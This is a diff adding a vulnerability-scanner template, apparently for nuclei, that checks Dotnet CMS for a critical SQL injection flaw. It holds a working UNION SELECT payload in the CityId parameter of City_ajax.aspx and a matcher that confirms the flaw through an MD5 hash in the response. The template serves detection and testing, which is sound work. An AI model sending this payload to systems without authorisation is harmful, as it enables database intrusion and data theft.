@@ -1,0 +1,35 @@
+id: dotnetcms-sqli
+name: Dotnet CMS - SQL Injection
+author: ritikchaddha
+severity: critical
+description: Dotnet CMS contains a SQL injection vulnerability. An attacker can possibly obtain sensitive information from a database, modify data, and execute unauthorized administrative operations in the context of the affected site.
+tags:
+- dotnetcms
+- dotnet
+- sqli
+- intrusive
+- vuln
+- nuclei
+references:
+- https://www.cnblogs.com/rebeyond/p/4951418.html
+- http://wy.zone.ci/bug_detail.php?wybug_id=wooyun-2015-0150742
+info:
+  cwe-id: CWE-89
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+variables:
+  randstr: Y0Jr0XujiP6Y0Qyb
+requests:
+- method: GET
+  path:
+  - /user/City_ajax.aspx?CityId=33'union%20select%20sys.fn_sqlvarbasetostr(HashBytes('MD5','Y0Jr0XujiP6Y0Qyb')),2--
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - 0f808d12552539c1e7d34d6e939e4f3e
+  - type: status
+    status:
+    - 200
